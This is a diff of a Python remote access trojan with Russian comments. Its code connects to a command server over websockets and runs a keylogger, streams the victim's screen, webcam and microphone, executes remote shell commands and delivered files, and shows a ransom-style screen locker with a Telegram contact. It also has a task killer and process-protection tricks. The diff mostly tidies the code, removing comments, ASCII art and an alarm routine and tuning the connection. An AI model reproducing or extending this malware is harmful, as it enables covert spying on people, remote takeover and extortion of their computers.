@@ -33,7 +33,6 @@ try:
 except ImportError:
     HAVE_PIL = False
 
-# --- КОНФИГ ---
 CFG_B64 = "CFG_B64"
 CFG_KEY = "CFG_KEY"
 
@@ -51,7 +50,6 @@ SERVER_WS = cfg.get("server", "").strip().rstrip("/")
 CLIENT_TOKEN = cfg.get("token", "")
 CLIENT_ID = cfg.get("client_id", socket.gethostname().replace(" ", "_").lower())
 
-# --- СОСТОЯНИЕ ---
 ws_conn = None
 ws_loop = None
 ws_lock = threading.Lock()
@@ -65,7 +63,6 @@ _kl_running = False
 _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
 
-# --- ОТПРАВКА ---
 def _ensure_sender():
     if not hasattr(_ensure_sender, "thread") or not _ensure_sender.thread.is_alive():
         t = threading.Thread(target=_sender_loop, daemon=True)
@@ -78,12 +75,9 @@ def _sender_loop():
         except queue.Empty: continue
         with ws_lock:
             conn, loop = ws_conn, ws_loop
-        if not conn or not loop or not loop.is_running(): 
-            continue
-        try:
-            asyncio.run_coroutine_threadsafe(conn.send(payload), loop)
-        except Exception:
-            pass
+        if not conn or not loop or not loop.is_running(): continue
+        try: asyncio.run_coroutine_threadsafe(conn.send(payload), loop)
+        except: pass
 
 def send_ws_json(payload):
     _ensure_sender()
@@ -106,7 +100,6 @@ def send_ws_bin_direct(payload):
         return True
     except: return False
 
-# --- ЭФФЕКТЫ ---
 def effect_shake(duration=5):
     if sys.platform != "win32": return
     def _shake():
@@ -167,7 +160,6 @@ def effect_bsod(duration=5):
         except: pass
     threading.Thread(target=_show, daemon=True).start()
 
-# --- СКРИМЕР ---
 def run_screamer():
     if not HAVE_TK: return
     def _show():
@@ -179,48 +171,11 @@ def run_screamer():
             if winsound:
                 try: winsound.Beep(2500, 800)
                 except: pass
-            shown = False
-            if HAVE_PIL:
-                try:
-                    b64 = "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII="
-                    img = Image.open(io.BytesIO(base64.b64decode(b64)))
-                    img = img.resize((root.winfo_screenwidth(), root.winfo_screenheight()), Image.Resampling.LANCZOS)
-                    photo = ImageTk.PhotoImage(img)
-                    lbl = tk.Label(root, image=photo, bg="black")
-                    lbl.image = photo
-                    lbl.pack(expand=True)
-                    shown = True
-                except: pass
-            if not shown:
-                tk.Label(root, text="БУ!", fg="white", bg="black", font=("Arial", 200, "bold")).pack(expand=True)
+            tk.Label(root, text="БУ!", fg="white", bg="black", font=("Arial", 200, "bold")).pack(expand=True)
             root.after(3000, root.destroy)
             root.mainloop()
         except: pass
     threading.Thread(target=_show, daemon=True).start()
-
-# --- ВИНЛОКЕР С КОСОЙ ---
-REAPER_ASCII = """
-           ;::::;
-           ;::::; :;
-         ;:::::'   :;
-        ;:::::;     ;.
-       ,:::::'       ;           OOO\\
-       ::::::;       ;          OOOOO\\
-       ;:::::;       ;         OOOOOOOO
-      ,;::::::;     ;'         / OOOOOOO
-    ;:::::::::`. ,,,;.        /  / DOOOOOO
-  .';:::::::::::::::::;,     /  /     DOOOO
-,::::::;::::::;;;;::::;,   /  /        DOOO
-;`::::::`'::::::;;;::::: ,#/  /          DOOO
-:`:::::::`;::::::;;::: ;::#  /            DOOO
-::`:::::::`;:::::::: ;::::# /              DOO
-`:`:::::::`;:::::: ;::::::#/               DOO
-:::`:::::::`;; ;:::::::::##                OO
-::::`:::::::`;::::::::;:::#                OO
-`:::::`::::::::::::;'`:;::#                O
-  `:::::`::::::::;' /  / `:#
-   ::::::`:::::;'  /  /   `#
-"""
 
 def run_locker(password, text, tg_contact):
     global _locker_window
@@ -249,33 +204,13 @@ def run_locker(password, text, tg_contact):
     frame.place(relx=0.5, rely=0.5, anchor="center")
 
     tk.Label(frame, text="!!! ВНИМАНИЕ !!!", font=("Impact", 40, "bold"), fg="red", bg="#000000").pack(pady=(0, 20))
-    
-    reaper_label = tk.Label(frame, text="", font=("Consolas", 12, "bold"), fg="#ffffff", bg="#000000", justify="left", anchor="w")
-    reaper_label.pack(pady=(0, 10))
-    
-    text_frame = tk.Frame(frame, bg="#000000")
-    tk.Label(text_frame, text=text, font=("Consolas", 14, "bold"), fg="#ff3333", bg="#000000", justify="left", wraplength=900).pack(pady=(0, 20))
+    tk.Label(frame, text=text, font=("Consolas", 14, "bold"), fg="#ff3333", bg="#000000", justify="left", wraplength=900).pack(pady=(0, 20))
 
-    entry = tk.Entry(text_frame, font=("Consolas", 18, "bold"), width=30, justify="center", bg="#0a0a0a", fg="#ff0000", insertbackground="#ff0000", relief="flat", bd=10)
+    entry = tk.Entry(frame, font=("Consolas", 18, "bold"), width=30, justify="center", bg="#0a0a0a", fg="#ff0000", insertbackground="#ff0000", relief="flat", bd=10)
     entry.pack(pady=(0, 20))
-    
+    entry.focus_force()
+
     tk.Label(frame, text=f"Контакт: {tg_contact}", fg="#777777", bg="#000000", font=("Consolas", 14, "bold")).pack(pady=10)
-
-    reaper_lines = REAPER_ASCII.strip().split('\n')
-    current_line = [0]
-
-    def animate():
-        if unlocked.is_set(): return
-        if current_line[0] < len(reaper_lines):
-            reaper_label.config(text="\n".join(reaper_lines[:current_line[0] + 1]))
-            current_line[0] += 1
-            reaper_label.config(fg=random.choice(["#ffffff", "#ff0000", "#aaaaaa"]))
-            _locker_window.after(50, animate)
-        else:
-            text_frame.pack(pady=(0, 20))
-            entry.focus_force()
-
-    _locker_window.after(300, animate)
 
     def check(_=None):
         if entry.get().strip() == password:
@@ -308,25 +243,6 @@ def run_locker(password, text, tg_contact):
             time.sleep(1.0)
 
     threading.Thread(target=_taskkiller, daemon=True).start()
-
-    def _alarm():
-        base = os.path.dirname(os.path.abspath(sys.argv[0]))
-        ap = os.path.join(base, "alarm.mp3")
-        if os.path.exists(ap) and pygame:
-            try:
-                pygame.mixer.init(); pygame.mixer.music.load(ap); pygame.mixer.music.set_volume(1.0); pygame.mixer.music.play(-1)
-                unlocked.wait(); return
-            except: pass
-        if winsound:
-            while not unlocked.is_set():
-                try:
-                    winsound.Beep(800, 180)
-                    if unlocked.is_set(): break
-                    winsound.Beep(1200, 180)
-                except: pass
-                time.sleep(0.1)
-
-    threading.Thread(target=_alarm, daemon=True).start()
     _locker_window.mainloop()
 
 def unlock_locker():
@@ -336,7 +252,6 @@ def unlock_locker():
         except: pass
         _locker_window = None
 
-# --- ЗАЩИТА ---
 def make_critical():
     if sys.platform != "win32": return
     try:
@@ -371,7 +286,6 @@ def kill_rat():
     except: pass
     os._exit(0)
 
-# --- СИСТЕМА ---
 def sys_info(cmd):
     if not psutil:
         send_ws_json({"type": "log", "text": "pip install psutil"})
@@ -410,7 +324,6 @@ def run_file_b64(filename, b64data):
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
 
-# --- КЕЙЛОГГЕР ---
 def start_keylogger():
     global _kl_running, _kl_hook
     if keyboard is None:
@@ -460,7 +373,6 @@ def kl_flush_worker():
 
 threading.Thread(target=kl_flush_worker, daemon=True).start()
 
-# --- СТРИМИНГ ---
 def stream_screen(fps=30, quality=80, maxw=1280):
     if not cv2 or not np: return
     try: import mss
@@ -499,7 +411,7 @@ def stream_webcam():
         
     if not cap.isOpened(): return
 
-    cap.set(cv2.CAP_PROP_FRAME_WIDTH, 480) # Уменьшили разрешение
+    cap.set(cv2.CAP_PROP_FRAME_WIDTH, 480)
     cap.set(cv2.CAP_PROP_FRAME_HEIGHT, 480)
     cap.set(cv2.CAP_PROP_FPS, 15)
     
@@ -513,7 +425,7 @@ def stream_webcam():
             ok, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 60])
             if ok:
                 send_ws_bin_direct(b"WEBCAM:" + buf.tobytes())
-            time.sleep(0.05) # ~20 fps
+            time.sleep(0.05)
     except: pass
     finally:
         cap.release()
@@ -526,13 +438,11 @@ def stream_mic():
     def callback(indata, frames, time_info, status):
         if _mic_stop_event.is_set(): return
         try:
-            # Телефонное качество - меньше нагрузки на сеть
             pcm = (indata * 32767).astype(np.int16).tobytes() 
             send_ws_bin_direct(b"MIC:" + pcm)
         except: pass
 
     try:
-        # Частота 8000 Hz (телефон). Меньше пакетов - меньше лагов.
         with sd.InputStream(channels=1, samplerate=8000, dtype="int16", 
                             callback=callback, blocksize=1024, latency='low'):
             while not _mic_stop_event.is_set():
@@ -540,7 +450,6 @@ def stream_mic():
     except Exception as e:
         pass
 
-# --- КОМАНДЫ ---
 def _run_cmd_shell(cmd):
     try:
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
@@ -626,7 +535,6 @@ def handle_command(cmd):
     else:
         threading.Thread(target=_run_cmd_shell, args=(cmd,), daemon=True).start()
 
-# --- СОЕДИНЕНИЕ ---
 async def connect():
     global ws_conn, ws_loop
     ws_loop = asyncio.get_running_loop()
@@ -634,7 +542,12 @@ async def connect():
     ssl_ctx = ssl._create_unverified_context() if url.startswith("wss") else None
     while True:
         try:
-            async with websockets.connect(url, max_size=200 * 1024 * 1024, ssl=ssl_ctx, ping_interval=20, ping_timeout=20) as ws:
+            async with websockets.connect(url, max_size=200 * 1024 * 1024, ssl=ssl_ctx, ping_interval=20, ping_timeout=20, close_timeout=5, compression=None) as ws:
+                try:
+                    sock = ws.transport.get_extra_info('socket')
+                    if sock:
+                        sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
+                except: pass
                 ws_conn = ws
                 send_ws_json({"type": "log", "text": f"[AGENT] подключён как {CLIENT_ID}"})
                 async for msg in ws:
